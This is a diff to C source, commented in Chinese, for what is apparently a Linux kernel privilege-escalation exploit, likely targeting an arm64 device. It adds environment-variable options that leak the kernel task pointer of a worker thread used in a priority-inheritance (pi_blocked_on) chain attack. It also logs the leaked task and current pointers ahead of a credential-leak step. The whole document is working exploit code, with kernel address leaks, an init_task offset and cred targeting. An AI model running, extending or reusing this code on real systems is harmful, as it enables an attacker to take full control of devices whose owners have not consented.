@@ -3205,6 +3205,17 @@ static void *w_thr(void *a)
         } else mark("sb-abs rejected(not 16K aligned)");
     }
     pin_cpu(getenv("G12_W_CPU") ? atoi(getenv("G12_W_CPU")) : 4);
+    /* ★A615: 链走的是**本线程**的 pi_blocked_on（main 对 g_tid_w 调 sched_setattr），
+     * 所以 victim task 必须是 W 自己。在主线程泄漏 current 拿到的是主线程的 task，
+     * 两者可能不是同一个 ⇒ 在这里泄漏，让 g_cur = W 的 task。 */
+    if (getenv("G12_LEAK_IN_W")) {
+        int ok = 0;
+        if (!ok) ok = leak_current_v4();
+        if (!ok) ok = leak_current_v2();
+        if (!ok) ok = leak_current();
+        { char _m[128]; snprintf(_m, sizeof _m, "w-leak ok=%d gcur=%llx", ok,
+            (unsigned long long)g_cur); mark(_m); }
+    }
     if (!getenv("G12_SKIP_LEAK") && !getenv("G12_SB_ABS")) {
         if (getenv("G12_LEAK_VERIFY")) leak_own_stack_verify();   /* ★A330: 双次一致才采用 */
         else leak_own_stack();
@@ -4236,7 +4247,11 @@ int main(int argc, char **argv)
      * x25==x20 cross-check) is authoritative and repeats exactly:
      *   0xffffffd5cdcba280 hits=62/91 x25==x20 35
      * and v1 stays as the last resort. */
-    if (getenv("G12_SKIP_SLIDE")) {                 /* ★A390: 只跳 slide，仍要 g_task（cred 步骤需要） */
+    if (getenv("G12_LEAK_IN_W")) {                  /* ★A615: 泄漏已在 W 线程完成 */
+        if (!g_cur) { if (!leak_current_v4()) { if (!leak_current_v2()) leak_current(); } }
+        mark(g_cur ? "leak-in-w ok" : "leak-in-w failed");
+    }
+    else if (getenv("G12_SKIP_SLIDE")) {                 /* ★A390: 只跳 slide，仍要 g_task（cred 步骤需要） */
         if (getenv("G12_TASK_FROM_CUR")) { if (!leak_current_v2()) leak_current_v5(); }
     }
     else if (!leak_current_v4()) {     /* 2161: c1q 的 getuid x8 采样（OFF_SYS_GETUID 已本地化） */
@@ -4278,7 +4293,10 @@ int main(int argc, char **argv)
         else if (_t && _t[0]) g_task = (uint64_t)strtoull(_t, NULL, 0);
         else { const char *_tsb = getenv("G12_TASK_SB");
                if (_tsb && _tsb[0]) g_task = g_stack_base + (uint64_t)strtoull(_tsb, NULL, 0);
-               else                 g_task = g_text + OFF_INIT_TASK; }
+               else                 g_task = g_text + OFF_INIT_TASK;
+        { char _gt[128]; snprintf(_gt, sizeof _gt, "gtask=%llx gcur=%llx from_cur=%d",
+            (unsigned long long)g_task, (unsigned long long)g_cur,
+            getenv("G12_TASK_FROM_CUR") ? 1 : 0); mark(_gt); } }
     }
     if (g_probe == 15 || getenv("G12_CRED")) {
         g_my_cred = leak_cred();
